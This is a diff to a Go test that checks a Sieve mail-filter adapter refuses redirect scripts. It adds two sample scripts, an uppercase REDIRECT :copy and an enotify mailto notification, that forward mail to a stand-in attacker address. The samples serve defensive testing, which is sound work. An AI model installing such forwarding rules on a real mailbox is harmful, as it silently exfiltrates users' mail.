@@ -346,6 +346,17 @@ func TestSieveAdapterLedgerAndBlobs(t *testing.T) {
 	if err == nil || !strings.Contains(err.Error(), "nobody@evil.example") {
 		t.Errorf("policy scan = %v, want a refusal naming the address", err)
 	}
+	// RFC 5228 §8.1 identifiers are case-insensitive, and enotify's mailto:
+	// is the same exfiltration channel (AUTHZ-2).
+	for _, script := range []string{
+		"require \"copy\";\r\nREDIRECT :copy \"nobody@evil.example\";\r\n",
+		"require \"enotify\";\r\nnotify \"mailto:nobody@evil.example\";\r\n",
+	} {
+		err = f.adapter.CheckRedirectPolicy(ctx, f.account.ID, []byte(script))
+		if err == nil || !strings.Contains(err.Error(), "nobody@evil.example") {
+			t.Errorf("policy scan of %q = %v, want a refusal naming the address", script, err)
+		}
+	}
 	if err := f.adapter.CheckRedirectPolicy(ctx, f.account.ID, []byte("redirect \"unterminated")); err == nil {
 		t.Error("an unscannable script passed the policy gate; it must fail closed")
 	}
